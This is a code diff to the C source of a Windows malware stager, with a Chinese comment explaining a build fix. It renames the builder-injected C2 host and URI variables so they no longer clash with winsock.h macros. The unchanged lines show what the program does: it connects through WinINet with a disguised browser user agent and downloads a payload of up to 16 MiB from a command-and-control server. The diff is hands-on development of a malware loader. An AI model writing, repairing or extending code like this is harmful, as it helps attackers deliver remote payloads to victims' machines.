@@ -29,9 +29,15 @@
 /* Maximum number of bytes to download (16 MiB). */
 #define STAGER_MAX_PAYLOAD_BYTES (16UL * 1024UL * 1024UL)
 
-/* C2 connection parameters injected by the builder. */
-static const CHAR s_host[] = STAGER_HOST;
-static const CHAR s_uri[]  = STAGER_URI;
+/* C2 connection parameters injected by the builder.
+ *
+ * 注意：变量名必须带 g_stager_ 前缀。windows.h 会间接包含 winsock.h，而
+ * winsock.h 把 s_host / s_net / s_port 等老 BSD 兼容字段名定义成宏
+ * （s_host 展开为 S_un.S_un_b.s_b2）。若这里直接用 s_host 作变量名，
+ * 预处理器会把声明改写成对结构体字段的引用，编译报
+ * "expected '=', ',', ';' ... before '.' token"。 */
+static const CHAR g_stager_host[] = STAGER_HOST;
+static const CHAR g_stager_uri[]  = STAGER_URI;
 
 /**
  * WinMain — entry point.
@@ -58,9 +64,9 @@ INT WINAPI WinMain(
     WCHAR     wUri[256];
 
     /* Convert host and URI from narrow to wide for WinINet. */
-    if ( 0 == MultiByteToWideChar( CP_ACP, 0, s_host, -1, wHost, 256 ) )
+    if ( 0 == MultiByteToWideChar( CP_ACP, 0, g_stager_host, -1, wHost, 256 ) )
         return 1;
-    if ( 0 == MultiByteToWideChar( CP_ACP, 0, s_uri, -1, wUri, 256 ) )
+    if ( 0 == MultiByteToWideChar( CP_ACP, 0, g_stager_uri, -1, wUri, 256 ) )
         return 1;
 
     hInternet = InternetOpenW( L"Mozilla/5.0", INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, 0 );
